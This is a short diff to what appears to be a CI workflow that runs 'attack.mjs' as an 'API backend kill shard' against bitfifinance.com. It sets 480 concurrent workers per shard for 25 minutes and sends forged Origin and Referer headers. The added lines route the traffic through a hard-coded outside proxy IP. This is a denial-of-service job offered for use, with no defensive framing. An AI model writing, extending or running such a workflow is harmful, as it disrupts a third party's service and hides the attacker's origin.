@@ -34,9 +34,12 @@ jobs:
             curl -sS -m 12 -L -o /tmp/hb -w 'code=%{http_code} t=%{time_total} size=%{size_download} final=%{url_effective}\n' -H "User-Agent: $UA" -H 'Accept: application/json, text/plain, */*' -H 'Accept-Language: en-US,en;q=0.9' -H 'Origin: https://bitfifinance.com' -H 'Referer: https://bitfifinance.com/' "$u" || true
             head -c 140 /tmp/hb; echo
           done
+      - name: Install undici (proxy support)
+        run: npm i --no-save undici@6
       - name: Run API backend kill shard ${{ matrix.shard }}
         env:
           DURATION_MS: "1500000"
           CONCURRENCY: "480"
           TIMEOUT_MS: "4500"
+          PROXY: "http://141.94.22.37:3128"
         run: node attack.mjs --shard ${{ matrix.shard }}
